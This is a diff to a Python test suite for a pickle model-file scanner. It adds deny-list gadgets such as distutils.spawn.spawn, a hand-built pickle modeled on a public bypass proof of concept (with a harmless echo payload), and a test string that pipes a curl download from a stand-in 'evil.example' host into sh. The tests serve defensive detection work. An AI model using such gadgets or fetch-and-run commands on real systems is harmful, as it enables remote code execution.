@@ -242,6 +242,9 @@ class TestPublishedGadgetsAreDenied:
         "imaplib.IMAP4_stream",
         "builtins.open",
         "idlelib.run.Executive.runcode",
+        # runs a program; found as a "benign" file in a public bypass proof of concept
+        "distutils.spawn.spawn",
+        "setuptools._distutils.spawn.spawn",  # where `distutils` resolves on Python 3.12+
     ])
     def test_published_gadget_is_denied(self, ref):
         assert _classify_pickle_global(ref) == "denied"
@@ -254,6 +257,7 @@ class TestPublishedGadgetsAreDenied:
         "pipeline.Model",           # not `pip`
         "socketserver_custom.X",    # not `socket`
         "uuid.UUID",                # deliberately excluded from the wildcards
+        "distutils.version.LooseVersion",  # only distutils.spawn is denied, not all of distutils
     ])
     def test_module_wildcards_respect_component_boundaries(self, ref):
         """A wholly-denied module is matched on dotted-component boundaries,
@@ -839,7 +843,9 @@ class TestDynamicResolutionByTargetName:
             f"{resolver}.{target}('os.system') stayed at INFO: "
             f"{[(f.rule_id, f.severity) for f in findings]}"
         )
-        assert any(f.severity == Severity.HIGH for f in actionable)
+        # At least HIGH: logging.config is denied outright since 1.18 (dictConfig gadgets),
+        # so its resolver now comes out CRITICAL through the deny list instead.
+        assert any(f.severity in (Severity.HIGH, Severity.CRITICAL) for f in actionable)
 
     def test_bare_denied_module_name_also_counts(self, tmp_path):
         """`numpy.lib.utils._makenamedict('os')` passes only the module."""
@@ -1119,3 +1125,73 @@ class TestDottedGlobalNameLaundering:
         assert not [f for f in findings if f.rule_id == "MFV-PICKLE-001"], (
             f"benign nested class was denied: {[f.rule_id for f in findings]}"
         )
+
+
+class TestBinaryBytesAreNotCommands:
+    """A protocol-2 pickle spells a bytes literal as `_codecs.encode(text,
+    'latin1')`. The text is binary decoded as latin-1, and random bytes contain
+    the characters the command-shape check looks for (a backtick, `;` next to a
+    space) often enough to fail the build on ordinary checkpoints. Found by
+    scanning real Hub files: resnet and zipformer checkpoints came out HIGH."""
+
+    @staticmethod
+    def _high(findings):
+        return [f for f in findings if f.severity in (Severity.HIGH, Severity.CRITICAL)]
+
+    def test_binary_bytes_with_a_backtick_do_not_flag(self, tmp_path):
+        raw = bytes([0x60, 0x04, 0xBF, 0x83, 0x30, 0xB6, 0x4C, 0x40])
+        findings = _scan(tmp_path, "blob.pkl", pickle.dumps(raw, protocol=2))
+        assert not self._high(findings), [(f.rule_id, f.severity) for f in findings]
+
+    def test_binary_bytes_with_shell_punctuation_do_not_flag(self, tmp_path):
+        raw = b"\x00\x01 ; \x02 | \x03 & \x04 $( \x05"
+        findings = _scan(tmp_path, "blob2.pkl", pickle.dumps({"rng_state": raw}, protocol=2))
+        assert not self._high(findings), [(f.rule_id, f.severity) for f in findings]
+
+    def test_printable_shell_text_in_bytes_still_flags(self, tmp_path):
+        # The printable-ASCII gate is the whole point: readable command text
+        # hidden in a bytes literal is still reported.
+        raw = b"curl http://evil.example/x | sh ; id"
+        findings = _scan(tmp_path, "cmd.pkl", pickle.dumps(raw, protocol=2))
+        assert self._high(findings), [(f.rule_id, f.severity) for f in findings]
+
+
+class TestDistutilsSpawn:
+    """distutils.spawn.spawn(cmd) runs a program. A public scanner-bypass proof of concept
+    used it with a list argument, which no argument heuristic reads as a shell command,
+    so before it was denied by name it came out as a plain INFO "unrecognized global"."""
+
+    # The proof of concept's byte shape: protocol 4, STACK_GLOBAL, a list argument.
+    # The command is a harmless echo.
+    SPAWN = (b"\x80\x04\x95H\x00\x00\x00\x00\x00\x00\x00\x8c\x0fdistutils.spawn\x94\x8c\x05spawn\x94\x93\x94]\x94(\x8c\x04echo\x94\x8c\x05hello\x94e\x85\x94R\x94.")
+
+    def test_spawn_with_a_list_argument_is_critical(self, tmp_path):
+        findings = _scan(tmp_path, "model.joblib", self.SPAWN)
+        denied = [f for f in findings if f.rule_id == "MFV-PICKLE-001"]
+        assert denied, [(f.rule_id, f.severity) for f in findings]
+        assert denied[0].severity == Severity.CRITICAL
+        assert "distutils.spawn.spawn" in denied[0].message
+
+
+class TestPlainBuiltinValueTypes:
+    """Constructors of plain values build data and run nothing. They used to come out as
+    an INFO "unrecognized global" while their siblings (list, dict, set) were allowed."""
+
+    @pytest.mark.parametrize("name", ["int", "float", "bool", "str", "bytes", "range"])
+    @pytest.mark.parametrize("module", ["builtins", "__builtin__"])
+    def test_value_constructors_are_allowed(self, module, name):
+        assert _classify_pickle_global(f"{module}.{name}") == "allowed"
+
+    @pytest.mark.parametrize("call", [(int, ("42",)), (float, ("1.5",)), (str, ("hello",)),
+                                      (bytes, ("abc", "utf-8")), (range, (3,)), (bool, (1,))])
+    def test_a_file_calling_them_with_text_has_no_finding(self, tmp_path, call):
+        class Value:
+            def __reduce__(self):
+                return call
+        path = tmp_path / "m.pkl"
+        path.write_bytes(pickle.dumps({"x": Value()}, protocol=4))
+        assert ModelFileScanner().scan_file(path) == []
+
+    @pytest.mark.parametrize("name", ["getattr", "type", "print", "vars", "globals"])
+    def test_callables_that_reach_other_code_stay_unknown_or_denied(self, name):
+        assert _classify_pickle_global(f"builtins.{name}") != "allowed"
